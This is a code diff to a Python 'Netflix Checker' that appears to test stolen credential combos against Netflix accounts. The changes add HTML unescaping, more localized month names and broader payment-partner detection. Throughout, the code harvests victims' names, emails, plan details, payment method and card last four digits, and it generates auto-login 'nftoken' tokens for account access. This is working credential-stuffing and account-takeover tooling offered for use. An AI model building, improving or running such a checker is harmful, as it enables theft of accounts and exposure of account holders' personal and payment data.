@@ -1,6 +1,7 @@
-"""checker.py — Netflix Checker v8.4: fixed nftoken generation (falcor + curl_cffi), proxy removed."""
+"""checker.py — Netflix Checker v8.6: fixed nftoken generation (falcor + curl_cffi), proxy removed."""
 
 import contextlib
+import html
 import io
 import json
 import os
@@ -12,6 +13,7 @@ import zipfile
 from collections import defaultdict
 from dataclasses import dataclass, field
 from datetime import datetime
+from typing import Optional
 from urllib.parse import quote
 
 try:
@@ -231,6 +233,13 @@ _LOCALIZED_MONTHS = {
     "maggio": "May", "giugno": "June", "luglio": "July",
     "agosto": "August", "settembre": "September", "ottobre": "October",
     "dicembre": "December",
+    "januari": "January", "februari": "February", "maret": "March",
+    "mei": "May", "juni": "June", "juli": "July", "agustus": "August",
+    "oktober": "October", "desember": "December",
+    "ocak": "January", "şubat": "February", "mart": "March",
+    "nisan": "April", "mayıs": "May", "haziran": "June",
+    "temmuz": "July", "ağustos": "August", "eylül": "September",
+    "ekim": "October", "kasım": "November", "aralık": "December",
 }
 
 _TIER_FOLDER = {
@@ -386,6 +395,7 @@ def _parse_date(val) -> str:
         return ""
     s = str(val).strip().rstrip("Z")
     s = _decode_js_hex(s).replace("&nbsp;", " ").strip()
+    s = html.unescape(s)
     for loc, eng in _LOCALIZED_MONTHS.items():
         if loc.lower() in s.lower():
             s = re.sub(re.escape(loc), eng, s, flags=re.IGNORECASE)
@@ -564,7 +574,7 @@ def _extract_member_plan(html_text: str, react_ctx: dict) -> dict:
         num_extra = fv(fields.get("numExtraMembers"))
 
         if plan_name:
-            result["plan_name"] = str(plan_name)
+            result["plan_name"] = html.unescape(str(plan_name))
         if raw_quality:
             result["quality"] = QUALITY_MAP.get(str(raw_quality).upper(), str(raw_quality))
         if max_streams is not None:
@@ -607,7 +617,7 @@ def _extract_growth_account(html_text: str, react_ctx: dict) -> dict:
         decoded,
     )
     if m:
-        result["plan_name"] = m.group(1)
+        result["plan_name"] = html.unescape(m.group(1))
 
     if not result.get("plan_id"):
         pid = _deep_find(react_ctx, ["planId"])
@@ -616,7 +626,7 @@ def _extract_growth_account(html_text: str, react_ctx: dict) -> dict:
     if not result.get("plan_name"):
         pn = _deep_find(react_ctx, ["planName", "localizedPlanName"])
         if pn:
-            result["plan_name"] = str(pn)
+            result["plan_name"] = html.unescape(str(pn))
 
     if result.get("plan_name") and result["plan_name"].strip().lower() in _BAD_PLAN_NAMES:
         result.pop("plan_name", None)
@@ -681,31 +691,54 @@ def _extract_payment_info(html_text: str, react_ctx: dict) -> dict:
             f = pm.get(key, {})
             return f.get("value") if isinstance(f, dict) else f
 
-        partner = fv("partnerDisplayName")
-        is_third = fv("thirdPartyBillingPartner")
+        partner = (
+            fv("partnerDisplayName")
+            or fv("partnerName")
+            or fv("billingPartner")
+            or fv("thirdPartyBillingPartnerName")
+        )
+        display_text = fv("displayText")
         card_type = fv("creditCardType") or fv("paymentType")
         last_four = fv("cardLastFour") or fv("lastFourDigits") or fv("lastFour")
         alt_method = fv("paymentMethod")
-        display_text = fv("displayText")
-        result["is_third_party"] = bool(is_third)
-        result["partner_name"] = str(partner) if partner else ""
+
+        if not partner:
+            p2 = _deep_find(
+                react_ctx,
+                ["partnerDisplayName", "partnerName", "billingPartner", "paymentPartner"],
+            )
+            if p2 and str(p2).strip():
+                partner = str(p2).strip()
+
         parts = []
-        if partner and is_third:
-            parts.append(str(partner))
-            result["card_type"] = str(partner)
+        if partner and str(partner).strip():
+            partner_s = html.unescape(str(partner).strip())
+            result["partner_name"] = partner_s
+            result["card_type"] = partner_s
+            parts.append(partner_s)
+        elif display_text and str(display_text).strip():
+            dt = html.unescape(str(display_text).strip())
+            result["card_type"] = dt
+            parts.append(dt)
         elif card_type:
-            ct = str(card_type)
-            result["card_type"] = ct.upper() if len(ct) <= 10 else ct.title()
-            parts.append(result["card_type"])
+            ct = html.unescape(str(card_type).strip())
+            cu = ct.upper()
+            if cu in ("CC", "CREDIT_CARD", "CREDITCARD", "CREDIT CARD"):
+                ct_label = "Credit Card"
+            elif len(ct) <= 10:
+                ct_label = cu
+            else:
+                ct_label = ct.title()
+            result["card_type"] = ct_label
+            parts.append(ct_label)
             if last_four:
                 result["card_last4"] = str(last_four)
                 parts.append(f"···· {last_four}")
         elif alt_method:
-            method_str = str(alt_method).upper()
-            result["card_type"] = method_str
-            parts.append(method_str)
-        elif display_text:
-            parts.append(str(display_text))
+            am = html.unescape(str(alt_method).strip())
+            result["card_type"] = am
+            parts.append(am)
+
         result["payment"] = " ".join(parts) if parts else ""
     return result
 
@@ -715,7 +748,7 @@ def _extract_profiles_list(html_text: str, react_ctx: dict):
     names = []
     seen = set()
     for m in re.finditer(r'"profileName"\s*:\s*"([^"]{1,60})"', decoded):
-        name = m.group(1).strip()
+        name = html.unescape(m.group(1).strip())
         if name and name not in seen:
             seen.add(name)
             names.append(name)
@@ -723,7 +756,7 @@ def _extract_profiles_list(html_text: str, react_ctx: dict):
     def collect_profiles(obj):
         if isinstance(obj, dict):
             if "profileName" in obj and obj["profileName"]:
-                n = str(obj["profileName"]).strip()
+                n = html.unescape(str(obj["profileName"]).strip())
                 if n and n not in seen:
                     seen.add(n)
                     names.append(n)
@@ -1105,14 +1138,6 @@ def _encode_token(token: str) -> str:
 # ===== NFT token extraction =====
 
 def _find_token_in_json(obj):
-    """Walk a Netflix falcor / GraphQL response and return the token string.
-
-    Handles:
-      {"token": "TOKEN"}
-      {"account": {"token": {"default": {"value": "TOKEN"}}}}
-      {"account": {"token": {"default": "TOKEN"}}}
-      {"data": {"createAutoLoginToken": {"value": "TOKEN"}}}
-    """
     if isinstance(obj, dict):
         for key in ("token", "nftoken", "autoLoginToken", "netflixToken"):
             val = obj.get(key)
@@ -1344,7 +1369,7 @@ def _extract_all_details(html_text: str, combo_meta: dict, resp_headers: dict):
         m = re.search(r'([A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,})', decoded)
         if m:
             email = m.group(1)
-    email = str(email) if email else "Hidden"
+    email = html.unescape(str(email)) if email else "Hidden"
 
     cc = (
         userinfo.get("countryOfSignup")
@@ -1479,11 +1504,18 @@ def _extract_all_details(html_text: str, combo_meta: dict, resp_headers: dict):
         price = "N/A"
 
     card_display = pay_info.get("payment") or "N/A"
+    if card_display and card_display != "N/A":
+        card_display = html.unescape(card_display)
+
     owner_name = "N/A"
     if userinfo.get("firstName"):
         owner_name = " ".join(
             x for x in (userinfo.get("firstName"), userinfo.get("lastName")) if x
         )
+    if owner_name and owner_name != "N/A":
+        owner_name = html.unescape(owner_name)
+
+    pnames = [html.unescape(x) for x in pnames]
 
     verified_raw = str(
         userinfo.get(
